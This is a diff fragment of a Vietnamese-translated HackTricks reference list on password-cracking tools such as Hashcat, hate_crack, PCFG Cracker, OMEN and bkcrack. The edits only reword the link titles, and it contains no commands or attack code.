+- [4] [Tấn công kết hợp của Hashcat](https://hashcat.net/wiki/doku.php?id=combinator_attack)
+- [5] [Lập kế hoạch quản lý thông tin xác thực](https://pentestpartners.com/security-blog/estate-planning-of-credentials)
 - [6] [Kho lưu trữ HashcatRosetta](https://github.com/bandrel/HashcatRosetta)
-- [7] [Triển khai debug-file của Hashcat](https://github.com/hashcat/hashcat/blob/master/src/debugfile.c)
+- [7] [Cách triển khai tệp gỡ lỗi của Hashcat](https://github.com/hashcat/hashcat/blob/master/src/debugfile.c)
 - [8] [Trợ giúp dòng lệnh Hashcat](https://github.com/hashcat/hashcat/blob/master/docs/hashcat-help.md)
-- [9] [HashcatRosetta: Đọc phiến đá Rosetta của việc bẻ khóa mật khẩu](https://trustedsec.com/blog/hashcatrosetta-reading-the-rosetta-stone-of-password-cracking)
+- [9] [HashcatRosetta: Đọc Rosetta Stone về bẻ khóa mật khẩu](https://trustedsec.com/blog/hashcatrosetta-reading-the-rosetta-stone-of-password-cracking)
 - [10] [Kho lưu trữ và cách sử dụng PCFG Cracker](https://github.com/lakiw/pcfg_cracker)
 - [11] [Kho lưu trữ và hướng dẫn sử dụng OMEN](https://github.com/RUB-SysSec/OMEN)
-- [12] [Sự cố ban đầu và thiết kế suy ra rule của Spoonman](https://github.com/trustedsec/hate_crack/issues/169)
+- [12] [Vấn đề ban đầu của Spoonman và thiết kế suy ra quy tắc](https://github.com/trustedsec/hate_crack/issues/169)
 - [13] [Kho lưu trữ hate_crack và tài liệu về các cuộc tấn công](https://github.com/trustedsec/hate_crack)
 - [14] [Có gì mới trong hate_crack kể từ phiên bản 2.0](https://trustedsec.com/blog/whats-new-in-hate-crack-since-2-0)
 - [15] [Chính sách đích đến LLM của hate_crack](https://github.com/trustedsec/hate_crack/blob/main/hate_crack/llm.py)
 - [16] [Cách sử dụng bkcrack](https://github.com/kimci86/bkcrack/blob/master/readme.md)
-- [17] [Hướng dẫn known-plaintext của bkcrack](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
+- [17] [Hướng dẫn bkcrack với bản rõ đã biết](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
 {{#include ../banners/hacktricks-training.md}}
